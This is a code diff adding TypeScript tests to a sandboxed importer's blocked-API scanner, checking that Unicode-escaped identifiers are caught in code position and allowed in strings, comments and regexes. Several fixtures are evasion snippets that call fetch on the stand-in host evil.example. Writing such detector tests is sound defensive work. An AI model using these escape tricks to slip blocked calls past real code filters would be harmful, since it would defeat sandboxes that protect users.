@@ -359,6 +359,51 @@ async function main(): Promise<void> {
                 passResult.ok || (passResult.error !== IMPORT_ERROR.tooLarge && !passResult.error.startsWith('blocked API:')),
                 passResult.ok ? '' : passResult.error,
             );
+
+            // Unicode escapes in code position spell the same identifiers to
+            // the JS engine (fetch, globalThis, ...), so the scan must see
+            // the decoded text. Fixtures double-escape the backslash (`\\u`)
+            // so the source text handed to the importer literally contains
+            // `\u` — a single `\u` here would be decoded by this test file's
+            // own parser before the scanner ever saw it.
+            const escapedBlocked: Array<[string, string]> = [
+                ['escaped fetch (mid-identifier)', "f\\u0065tch('https://evil.example/x');"],
+                ['escaped fetch (brace escape at identifier start)', "\\u{66}etch('https://evil.example/x');"],
+                ['escaped fetch (adjacent escapes)', "\\u0066\\u0065tch('https://evil.example/x');"],
+                ['escaped globalThis (mid-identifier)', 'const g = glob\\u0061lThis;'],
+                ['escaped globalThis (brace escape at identifier start)', 'const g = \\u{67}lobalThis;'],
+                ['escaped fetch in template interpolation', "const u = `${f\\u0065tch('x')}`;"],
+                ['escaped Math.random', 'const r = M\\u0061th.random();'],
+                ['escaped dynamic import', "imp\\u006frt('x');"],
+                ['out-of-range code-position escape fails closed', 'const x = f\\u{110000}etch;'],
+            ];
+            for (const [label, snippet] of escapedBlocked) {
+                const escapedResult = await importRobotFromText(snippet);
+                check(
+                    `${label} is blocked`,
+                    !escapedResult.ok && escapedResult.error.startsWith('blocked API:'),
+                    escapedResult.ok ? 'unexpected ok' : escapedResult.error,
+                );
+            }
+
+            // The same escapes inside strings, comments, regex literals,
+            // and template-literal text are data, not identifiers, and
+            // must keep passing.
+            const escapedPassing: Array<[string, string]> = [
+                ['string-literal escape', "const s = 'f\\u0065tch';"],
+                ['comment escape', '// f\\u0065tch\nconst x = 1;'],
+                ['template-text escape', 'const t = `f\\u0065tch`;'],
+                ['regex-literal escape', 'const r = /f\\u0065tch/;'],
+            ];
+            for (const [label, snippet] of escapedPassing) {
+                const escapedPassResult = await importRobotFromText(snippet);
+                check(
+                    `${label} is not blocked`,
+                    escapedPassResult.ok ||
+                        (escapedPassResult.error !== IMPORT_ERROR.tooLarge && !escapedPassResult.error.startsWith('blocked API:')),
+                    escapedPassResult.ok ? '' : escapedPassResult.error,
+                );
+            }
         }
 
         // ---- d. slow URL times out (kept last: the only slow test) ----------
